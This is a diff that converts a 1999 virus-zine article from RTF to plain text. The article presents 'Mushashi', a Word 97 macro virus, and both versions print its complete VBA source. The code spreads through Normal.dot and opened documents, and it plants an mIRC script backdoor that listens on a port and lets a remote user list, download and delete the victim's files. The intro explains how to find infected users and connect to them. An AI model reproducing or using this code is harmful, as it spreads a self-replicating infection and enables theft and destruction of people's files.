@@ -1,197 +1,178 @@
-{\rtf1\ansi\ansicpg1252\uc1 \deff0\deflang1033\deflangfe1031{\fonttbl{\f0\froman\fcharset0\fprq2{\*\panose 02020603050405020304}Times New Roman;}{\f2\fmodern\fcharset0\fprq1{\*\panose 02070309020205020404}Courier New;}
-{\f250\froman\fcharset238\fprq2 Times New Roman CE;}{\f251\froman\fcharset204\fprq2 Times New Roman Cyr;}{\f253\froman\fcharset161\fprq2 Times New Roman Greek;}{\f254\froman\fcharset162\fprq2 Times New Roman Tur;}
-{\f255\froman\fcharset186\fprq2 Times New Roman Baltic;}{\f262\fmodern\fcharset238\fprq1 Courier New CE;}{\f263\fmodern\fcharset204\fprq1 Courier New Cyr;}{\f265\fmodern\fcharset161\fprq1 Courier New Greek;}
-{\f266\fmodern\fcharset162\fprq1 Courier New Tur;}{\f267\fmodern\fcharset186\fprq1 Courier New Baltic;}}{\colortbl;\red0\green0\blue0;\red0\green0\blue255;\red0\green255\blue255;\red0\green255\blue0;\red255\green0\blue255;\red255\green0\blue0;
-\red255\green255\blue0;\red255\green255\blue255;\red0\green0\blue128;\red0\green128\blue128;\red0\green128\blue0;\red128\green0\blue128;\red128\green0\blue0;\red128\green128\blue0;\red128\green128\blue128;\red192\green192\blue192;}{\stylesheet{
-\nowidctlpar\widctlpar\adjustright \fs20\lang1031\cgrid \snext0 Normal;}{\*\cs10 \additive Default Paragraph Font;}{\s15\nowidctlpar\widctlpar\adjustright \f2\fs20\lang1031\cgrid \sbasedon0 \snext15 Plain Text;}}{\info
-{\title =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=}{\author Multivitaminsaft}{\operator Multivitaminsaft}{\creatim\yr2000\mo6\dy27\hr23\min27}{\revtim\yr2000\mo6\dy27\hr23\min27}{\version2}{\edmins0}{\nofpages3}
-{\nofwords1152}{\nofchars6571}{\*\company  }{\nofcharsws8069}{\vern73}}\paperw11906\paperh16838\margl1152\margr1152\margt1417\margb1134 \deftab708\widowctrl\ftnbj\aenddoc\hyphhotz425\formshade\viewkind4\viewscale100\pgbrdrhead\pgbrdrfoot \fet0\sectd 
-\linex0\headery709\footery709\colsx709\endnhere\sectdefaultcl {\*\pnseclvl1\pnucrm\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl2\pnucltr\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl3\pndec\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl4
-\pnlcltr\pnstart1\pnindent720\pnhang{\pntxta )}}{\*\pnseclvl5\pndec\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl6\pnlcltr\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl7\pnlcrm\pnstart1\pnindent720\pnhang{\pntxtb (}
-{\pntxta )}}{\*\pnseclvl8\pnlcltr\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl9\pnlcrm\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}\pard\plain \s15\nowidctlpar\widctlpar\adjustright \f2\fs20\lang1031\cgrid {\fs16\cf16 
-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=}{\fs16\cf16 
-\par 
-\par }\pard \s15\nowidctlpar\widctlpar\adjustright {\fs16\cf16 Mushashi 10/99 by virtuallife [lz0]
-\par 
-\par 
-\par This virus is part of a case study using Mirc as a virus tool. Mushashi is a quite simple WM97-Virus which installs a Mirc-backdoor.
-\par 
-\par When the virus is executed it checks where it is and if normal or the active do
-cument needs to be infected. Afterwards it is scanning the harddrive for the Mirc Directory. Then it changes Mirc.ini and adds two scripts: One for the backdoor and one as a stealth script, so that the backdoor has some stealth ability in Mirc.
-\par 
-\par For using the backdoor, check the #vx chan for nicks who are joining and leaving at once, connect to them and their harddrive is open for some file operations. Just use /help in Mirc for the connection and file commands.
-\par 
-\par 
-\par 
-\par 
-\par 
-\par Private Sub Autoopen()
-\par 'Mushashi 10/99
-\par 'Payload: Installing a backdoor for MIRC
-\par Set nrl = Normal.ThisDocument.VBProject.VBComponents.Item(1).CodeModule
-\par Set act = ActiveDocument.VBProject.VBComponents.Item(1).CodeModule
-\par If InStr(1, act.lines(1, act.CountOfLines + 1), "Mushashi") = False Then act.InsertLines 1, ("Private Sub Autoopen" & vbCr & nrl.lines(2, nrl.CountOfLines))
-\par If InStr(1, nrl.lines(1, nrl.CountOfLines + 1), "Mushashi") = False Then nrl.InsertLines 1, ("Private Sub Autoclose" & vbCr & act.lines(2, act.CountOfLines))
-\par flag = GetSetting("Office", "Settings", "Mushashi", -1)
-\par If flag > -1 And flag < 60 Then GoTo Jump
-\par file = "default.ini"
-\par pfad = searchDir("c:\\", LCase("Mirc"), 1)
-\par If pfad = "" Then flag = 0: GoTo Jump
-\par Open pfad + "mirc.ini" For Input As #1
-\par Do While Not EOF(1)
-\par zeichen = zeichen + Input(1, #1)
-\par Loop
-\par Close #1
-\par If InStr(1, zeichen, file) > 1 Then flag = 0: GoTo Jump
-\par zaehler = InStr(1, zeichen, "[rfiles]")
-\par While InStr(zaehler, zeichen, "=") + 1 <> 1
-\par zaehler = InStr(zaehler, zeichen, "=") + 1
-\par Wend
-\par Index = Mid(zeichen, zaehler - 2, 1)
-\par zaehler = InStr(zaehler, zeichen, vbCr)
-\par If zaehler = 0 Then zaehler = Len(zeichen)
-\par zeichen = Mid(zeichen, 1, zaehler) + vbCrLf + "n" + Mid(Str(Index + 1), 2) + "=" & file + vbCrLf + "n" + Mid(Str(Index + 2), 2) + "=scripts.ini" + vbCrLf
-\par zaehler = InStr(1, zeichen, "[option]")
-\par zaehler = InStr(1, zeichen, "n1")
-\par For zaehler1 = 1 To 8: zaehler = InStr(1, zeichen, ","): Next
-\par zeichen = Mid(zeichen, 1, zaehler) + Str(Index + 2) + Mid(zeichen, zaehler + 2)
-\par Open pfad + "mirc.ini" For Output As #1
-\par Print #1, zeichen
-\par Close #1
-\par Open pfad + "scripts.ini" For Output As #1
-\par Print #1, "[script]" + vbCrLf + "n0=;" + vbCrLf
-\par Close #1
-\par Open pfad + file For Output As #1
-\par Print #1, vbCrLf + "[script]"
-\par Print #1, vbCrLf + "n0=alias lf \{"
-\par Print #1, vbCrLf + "n1=  "
-\par Print #1, vbCrLf + "n2=  socklisten lf 58 "
-\par Print #1, vbCrLf + "n3=\}"
-\par Print #1, vbCrLf + "n4=on 1:socklisten:lf:\{"
-\par Print #1, vbCrLf + "n5=  "
-\par Print #1, vbCrLf + "n6=  sockaccept sf"
-\par Print #1, vbCrLf + "n7=\}"
-\par Print #1, vbCrLf + "n8=alias tr \{"
-\par Print #1, vbCrLf + "n9= "
-\par Print #1, vbCrLf + "n10=  %sfpos = 0"
-\par Print #1, vbCrLf + "n11=  %sfname = $1"
-\par Print #1, vbCrLf + "n12=  %sflof = $lof($1)"
-\par Print #1, vbCrLf + "n13=  ;if ($sockerr > 0) return \}"
-\par Print #1, vbCrLf + "n14=  snpacket"
-\par Print #1, vbCrLf + "n15=\}"
-\par Print #1, vbCrLf + "n16=alias snpacket \{"
-\par Print #1, vbCrLf + "n17=  bread %sfname %sfpos 4096 &temp"
-\par Print #1, vbCrLf + "n18=  sockwrite sf &temp"
-\par Print #1, vbCrLf + "n19=  inc %sfpos $bvar(&temp,0)"
-\par Print #1, vbCrLf + "n20=  "
-\par Print #1, vbCrLf + "n21=\}"
-\par Print #1, vbCrLf + "n22=on 1:sockwrite:sf:\{"
-\par Print #1, vbCrLf + "n23=   if ($sockerr > 0) \{ sockclose sf | return \}"
-\par Print #1, vbCrLf + "n24=  if (%sfpos >= %sflof) \{"
-\par Print #1, vbCrLf + "n25= "
-\par Print #1, vbCrLf + "n26=    return"
-\par Print #1, vbCrLf + "n27=  \}"
-\par Print #1, vbCrLf + "n28=  snpacket"
-\par Print #1, vbCrLf + "n29=\}"
-\par Print #1, vbCrLf + "n30=ON 1:SOCKREAD:sf \{"
-\par Print #1, vbCrLf + "n31=  :begin"
-\par Print #1, vbCrLf + "n32=  sockread %tempvar"
-\par Print #1, vbCrLf + "n33=  if ($sockbr == 0) \{ return \}"
-\par Print #1, vbCrLf + "n34=  "
-\par Print #1, vbCrLf + "n35=  Set %befehl $gettok(%tempvar,1,32)"
-\par Print #1, vbCrLf + "n36=  ; Dir -Order"
-\par Print #1, vbCrLf + "n37=  If %befehl == dir \{"
-\par Print #1, vbCrLf + "n38=    cat $gettok(%tempvar,2,32)"
-\par Print #1, vbCrLf + "n39=    /tr cat.txt"
-\par Print #1, vbCrLf + "n40=    Return  "
-\par Print #1, vbCrLf + "n41=  \}"
-\par Print #1, vbCrLf + "n42=  ; File Order"
-\par Print #1, vbCrLf + "n43=  if %befehl == file \{"
-\par Print #1, vbCrLf + "n44=    tr $gettok(%tempvar,2,32)"
-\par Print #1, vbCrLf + "n45=  \}"
-\par Print #1, vbCrLf + "n46=  ; Del -Order"
-\par Print #1, vbCrLf + "n47=  if %befehl == del \{"
-\par Print #1, vbCrLf + "n48=    remove $gettok(%tempvar,2,32)  "
-\par Print #1, vbCrLf + "n49=  \}"
-\par Print #1, vbCrLf + "n50=  goto begin"
-\par Print #1, vbCrLf + "n51= \}"
-\par Print #1, vbCrLf + "n52=alias rf  \{"
-\par Print #1, vbCrLf + "n53=  echo Connecting  "
-\par Print #1, vbCrLf + "n54=  sockopen rf $1 58"
-\par Print #1, vbCrLf + "n55=\}"
-\par Print #1, vbCrLf + "n56=Alias file \{"
-\par Print #1, vbCrLf + "n57=  sockwrite -n rf file $1"
-\par Print #1, vbCrLf + "n58=  Set %rfname $nopath($1)"
-\par Print #1, vbCrLf + "n59=\}"
-\par Print #1, vbCrLf + "n60=Alias dir \{"
-\par Print #1, vbCrLf + "n61=  sockwrite -n rf dir $1"
-\par Print #1, vbCrLf + "n62=  if ($exists(dir.txt) == $true) remove dir.txt"
-\par Print #1, vbCrLf + "n63=  Set %rfname dir.txt"
-\par Print #1, vbCrLf + "n64=\}"
-\par Print #1, vbCrLf + "n65=Alias del \{"
-\par Print #1, vbCrLf + "n66=  sockwrite -n rf del $1"
-\par Print #1, vbCrLf + "n67=\}"
-\par Print #1, vbCrLf + "n68=alias ip /echo $ip"
-\par Print #1, vbCrLf + "n69=on 1:sockread:rf:\{"
-\par Print #1, vbCrLf + "n70=  :nextpacket"
-\par Print #1, vbCrLf + "n71=  sockread &temp"
-\par Print #1, vbCrLf + "n72=  bwrite %rfname -1 &temp"
-\par Print #1, vbCrLf + "n73=  if ($sock(rf).rq > 0) goto nextpacket"
-\par Print #1, vbCrLf + "n74=  If %rfname == dir.txt loadbuf -s dir.txt"
-\par Print #1, vbCrLf + "n75=\}"
-\par Print #1, vbCrLf + "n76=alias cat \{"
-\par Print #1, vbCrLf + "n77=  Set %i 0"
-\par Print #1, vbCrLf + "n78=  Set %fdir $1"
-\par Print #1, vbCrLf + "n79=  write -c cat.txt $me using the IP Address: Print #1, vbCrLf + $ip $crlf Files: $crlf"
-\par Print #1, vbCrLf + "n80=  :jump"
-\par Print #1, vbCrLf + "n81=  inc %i"
-\par Print #1, vbCrLf + "n82=  Set %fname $findfile(%fdir,*.*,%i)"
-\par Print #1, vbCrLf + "n83=  if %fname == $null goto done"
-\par Print #1, vbCrLf + "n84=  if $nofile(%fname) != %fdir goto done"
-\par Print #1, vbCrLf + "n85=  write cat.txt %fname $crlf"
-\par Print #1, vbCrLf + "n86=  goto jump"
-\par Print #1, vbCrLf + "n87=  :done"
-\par Print #1, vbCrLf + "n88=  %i = 0"
-\par Print #1, vbCrLf + "n89=  write cat.txt $crlf Dircetories:  $crlf"
-\par Print #1, vbCrLf + "n90=  :jump1"
-\par Print #1, vbCrLf + "n91=  Inc %i "
-\par Print #1, vbCrLf + "n92=  Set %fdirs $finddir(%fdir,*,%i,1)"
-\par Print #1, vbCrLf + "n93=  if %fdirs == $null goto done1"
-\par Print #1, vbCrLf + "n94=  write cat.txt %fdirs $crlf"
-\par Print #1, vbCrLf + "n95=  goto jump1"
-\par Print #1, vbCrLf + "n96=  :done1"
-\par Print #1, vbCrLf + "n97=  write cat.txt *END*"
-\par Print #1, vbCrLf + "n98=\}"
-\par Print #1, vbCrLf + "n99=alias help \{ echo 0 $Str(- ,4)  | echo Welcome
- to Mushashi | echo ----------------- | echo 3 by VL(lz0) 10/99 | echo 0 $Str(- ,4) | echo 3 $1 Available orders:| echo  Help, Start <ip>, End , | echo  dir <path>, file <file>, del <file> \}"+ vbCrLf 
-\par Close #1
-\par SaveSetting "Office", "Settings", "Mushashi", 1
-\par Exit Sub
-\par Jump:
-\par SaveSetting "Office", "Settings", "Mushashi", flag + 1
-\par End Sub
-\par Function searchDir(path, target, level)
-\par Dim cat(60)
-\par counter = 0
-\par temp = LCase(Dir(path + "*", vbDirectory))
-\par While temp <> ""
-\par If InStr(1, temp, ".") = 0 Then
-\par cat(counter) = temp
-\par counter = counter + 1
-\par End If
-\par temp = LCase(Dir)
-\par Wend
-\par counter = 0
-\par While cat(counter) <> ""
-\par If searchDir <> "" Then Exit Function
-\par If InStr(1, cat(counter), target) <> 0 Then
-\par searchDir = path + cat(counter) + "\\": Exit Function
-\par Else
-\par If level < 3 Then searchDir = searchDir(path + cat(counter) + "\\", target, level + 1)
-\par End If
-\par counter = counter + 1
-\par Wend
-\par End Function
-\par 
-\par }{\fs16\cf16 =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=}{\fs16\cf16 
-\par }}
+=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+
+Mushashi 10/99 by virtuallife [lz0]
+
+This virus is part of a case study using Mirc as a virus tool. Mushashi is a quite simple WM97-Virus which installs a Mirc-backdoor.
+
+When the virus is executed it checks where it is and if normal or the active document needs to be infected. Afterwards it is scanning the harddrive for the Mirc Directory. Then it changes Mirc.ini and adds two scripts: One for the backdoor and one as a stealth script, so that the backdoor has some stealth ability in Mirc.
+
+For using the backdoor, check the #vx chan for nicks who are joining and leaving at once, connect to them and their harddrive is open for some file operations. Just use /help in Mirc for the connection and file commands.
+
+Private Sub Autoopen()
+'Mushashi 10/99
+'Payload: Installing a backdoor for MIRC
+Set nrl = Normal.ThisDocument.VBProject.VBComponents.Item(1).CodeModule
+Set act = ActiveDocument.VBProject.VBComponents.Item(1).CodeModule
+If InStr(1, act.lines(1, act.CountOfLines + 1), "Mushashi") = False Then act.InsertLines 1, ("Private Sub Autoopen" & vbCr & nrl.lines(2, nrl.CountOfLines))
+If InStr(1, nrl.lines(1, nrl.CountOfLines + 1), "Mushashi") = False Then nrl.InsertLines 1, ("Private Sub Autoclose" & vbCr & act.lines(2, act.CountOfLines))
+flag = GetSetting("Office", "Settings", "Mushashi", -1)
+If flag > -1 And flag < 60 Then GoTo Jump
+file = "default.ini"
+pfad = searchDir("c:\", LCase("Mirc"), 1)
+If pfad = "" Then flag = 0: GoTo Jump
+Open pfad + "mirc.ini" For Input As #1
+Do While Not EOF(1)
+zeichen = zeichen + Input(1, #1)
+Loop
+Close #1
+If InStr(1, zeichen, file) > 1 Then flag = 0: GoTo Jump
+zaehler = InStr(1, zeichen, "[rfiles]")
+While InStr(zaehler, zeichen, "=") + 1 <> 1
+zaehler = InStr(zaehler, zeichen, "=") + 1
+Wend
+Index = Mid(zeichen, zaehler - 2, 1)
+zaehler = InStr(zaehler, zeichen, vbCr)
+If zaehler = 0 Then zaehler = Len(zeichen)
+zeichen = Mid(zeichen, 1, zaehler) + vbCrLf + "n" + Mid(Str(Index + 1), 2) + "=" & file + vbCrLf + "n" + Mid(Str(Index + 2), 2) + "=scripts.ini" + vbCrLf
+zaehler = InStr(1, zeichen, "[option]")
+zaehler = InStr(1, zeichen, "n1")
+For zaehler1 = 1 To 8: zaehler = InStr(1, zeichen, ","): Next
+zeichen = Mid(zeichen, 1, zaehler) + Str(Index + 2) + Mid(zeichen, zaehler + 2)
+Open pfad + "mirc.ini" For Output As #1
+Print #1, zeichen
+Close #1
+Open pfad + "scripts.ini" For Output As #1
+Print #1, "[script]" + vbCrLf + "n0=;" + vbCrLf
+Close #1
+Open pfad + file For Output As #1
+Print #1, vbCrLf + "[script]"
+Print #1, vbCrLf + "n0=alias lf {"
+Print #1, vbCrLf + "n1=  "
+Print #1, vbCrLf + "n2=  socklisten lf 58 "
+Print #1, vbCrLf + "n3=}"
+Print #1, vbCrLf + "n4=on 1:socklisten:lf:{"
+Print #1, vbCrLf + "n5=  "
+Print #1, vbCrLf + "n6=  sockaccept sf"
+Print #1, vbCrLf + "n7=}"
+Print #1, vbCrLf + "n8=alias tr {"
+Print #1, vbCrLf + "n9= "
+Print #1, vbCrLf + "n10=  %sfpos = 0"
+Print #1, vbCrLf + "n11=  %sfname = $1"
+Print #1, vbCrLf + "n12=  %sflof = $lof($1)"
+Print #1, vbCrLf + "n13=  ;if ($sockerr > 0) return }"
+Print #1, vbCrLf + "n14=  snpacket"
+Print #1, vbCrLf + "n15=}"
+Print #1, vbCrLf + "n16=alias snpacket {"
+Print #1, vbCrLf + "n17=  bread %sfname %sfpos 4096 &temp"
+Print #1, vbCrLf + "n18=  sockwrite sf &temp"
+Print #1, vbCrLf + "n19=  inc %sfpos $bvar(&temp,0)"
+Print #1, vbCrLf + "n20=  "
+Print #1, vbCrLf + "n21=}"
+Print #1, vbCrLf + "n22=on 1:sockwrite:sf:{"
+Print #1, vbCrLf + "n23=   if ($sockerr > 0) { sockclose sf | return }"
+Print #1, vbCrLf + "n24=  if (%sfpos >= %sflof) {"
+Print #1, vbCrLf + "n25= "
+Print #1, vbCrLf + "n26=    return"
+Print #1, vbCrLf + "n27=  }"
+Print #1, vbCrLf + "n28=  snpacket"
+Print #1, vbCrLf + "n29=}"
+Print #1, vbCrLf + "n30=ON 1:SOCKREAD:sf {"
+Print #1, vbCrLf + "n31=  :begin"
+Print #1, vbCrLf + "n32=  sockread %tempvar"
+Print #1, vbCrLf + "n33=  if ($sockbr == 0) { return }"
+Print #1, vbCrLf + "n34=  "
+Print #1, vbCrLf + "n35=  Set %befehl $gettok(%tempvar,1,32)"
+Print #1, vbCrLf + "n36=  ; Dir -Order"
+Print #1, vbCrLf + "n37=  If %befehl == dir {"
+Print #1, vbCrLf + "n38=    cat $gettok(%tempvar,2,32)"
+Print #1, vbCrLf + "n39=    /tr cat.txt"
+Print #1, vbCrLf + "n40=    Return  "
+Print #1, vbCrLf + "n41=  }"
+Print #1, vbCrLf + "n42=  ; File Order"
+Print #1, vbCrLf + "n43=  if %befehl == file {"
+Print #1, vbCrLf + "n44=    tr $gettok(%tempvar,2,32)"
+Print #1, vbCrLf + "n45=  }"
+Print #1, vbCrLf + "n46=  ; Del -Order"
+Print #1, vbCrLf + "n47=  if %befehl == del {"
+Print #1, vbCrLf + "n48=    remove $gettok(%tempvar,2,32)  "
+Print #1, vbCrLf + "n49=  }"
+Print #1, vbCrLf + "n50=  goto begin"
+Print #1, vbCrLf + "n51= }"
+Print #1, vbCrLf + "n52=alias rf  {"
+Print #1, vbCrLf + "n53=  echo Connecting  "
+Print #1, vbCrLf + "n54=  sockopen rf $1 58"
+Print #1, vbCrLf + "n55=}"
+Print #1, vbCrLf + "n56=Alias file {"
+Print #1, vbCrLf + "n57=  sockwrite -n rf file $1"
+Print #1, vbCrLf + "n58=  Set %rfname $nopath($1)"
+Print #1, vbCrLf + "n59=}"
+Print #1, vbCrLf + "n60=Alias dir {"
+Print #1, vbCrLf + "n61=  sockwrite -n rf dir $1"
+Print #1, vbCrLf + "n62=  if ($exists(dir.txt) == $true) remove dir.txt"
+Print #1, vbCrLf + "n63=  Set %rfname dir.txt"
+Print #1, vbCrLf + "n64=}"
+Print #1, vbCrLf + "n65=Alias del {"
+Print #1, vbCrLf + "n66=  sockwrite -n rf del $1"
+Print #1, vbCrLf + "n67=}"
+Print #1, vbCrLf + "n68=alias ip /echo $ip"
+Print #1, vbCrLf + "n69=on 1:sockread:rf:{"
+Print #1, vbCrLf + "n70=  :nextpacket"
+Print #1, vbCrLf + "n71=  sockread &temp"
+Print #1, vbCrLf + "n72=  bwrite %rfname -1 &temp"
+Print #1, vbCrLf + "n73=  if ($sock(rf).rq > 0) goto nextpacket"
+Print #1, vbCrLf + "n74=  If %rfname == dir.txt loadbuf -s dir.txt"
+Print #1, vbCrLf + "n75=}"
+Print #1, vbCrLf + "n76=alias cat {"
+Print #1, vbCrLf + "n77=  Set %i 0"
+Print #1, vbCrLf + "n78=  Set %fdir $1"
+Print #1, vbCrLf + "n79=  write -c cat.txt $me using the IP Address: Print #1, vbCrLf + $ip $crlf Files: $crlf"
+Print #1, vbCrLf + "n80=  :jump"
+Print #1, vbCrLf + "n81=  inc %i"
+Print #1, vbCrLf + "n82=  Set %fname $findfile(%fdir,*.*,%i)"
+Print #1, vbCrLf + "n83=  if %fname == $null goto done"
+Print #1, vbCrLf + "n84=  if $nofile(%fname) != %fdir goto done"
+Print #1, vbCrLf + "n85=  write cat.txt %fname $crlf"
+Print #1, vbCrLf + "n86=  goto jump"
+Print #1, vbCrLf + "n87=  :done"
+Print #1, vbCrLf + "n88=  %i = 0"
+Print #1, vbCrLf + "n89=  write cat.txt $crlf Dircetories:  $crlf"
+Print #1, vbCrLf + "n90=  :jump1"
+Print #1, vbCrLf + "n91=  Inc %i "
+Print #1, vbCrLf + "n92=  Set %fdirs $finddir(%fdir,*,%i,1)"
+Print #1, vbCrLf + "n93=  if %fdirs == $null goto done1"
+Print #1, vbCrLf + "n94=  write cat.txt %fdirs $crlf"
+Print #1, vbCrLf + "n95=  goto jump1"
+Print #1, vbCrLf + "n96=  :done1"
+Print #1, vbCrLf + "n97=  write cat.txt *END*"
+Print #1, vbCrLf + "n98=}"
+Print #1, vbCrLf + "n99=alias help { echo 0 $Str(- ,4)  | echo Welcome to Mushashi | echo ----------------- | echo 3 by VL(lz0) 10/99 | echo 0 $Str(- ,4) | echo 3 $1 Available orders:| echo  Help, Start <ip>, End , | echo  dir <path>, file <file>, del <file> }"+ vbCrLf 
+Close #1
+SaveSetting "Office", "Settings", "Mushashi", 1
+Exit Sub
+Jump:
+SaveSetting "Office", "Settings", "Mushashi", flag + 1
+End Sub
+Function searchDir(path, target, level)
+Dim cat(60)
+counter = 0
+temp = LCase(Dir(path + "*", vbDirectory))
+While temp <> ""
+If InStr(1, temp, ".") = 0 Then
+cat(counter) = temp
+counter = counter + 1
+End If
+temp = LCase(Dir)
+Wend
+counter = 0
+While cat(counter) <> ""
+If searchDir <> "" Then Exit Function
+If InStr(1, cat(counter), target) <> 0 Then
+searchDir = path + cat(counter) + "\": Exit Function
+Else
+If level < 3 Then searchDir = searchDir(path + cat(counter) + "\", target, level + 1)
+End If
+counter = counter + 1
+Wend
+End Function
+
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
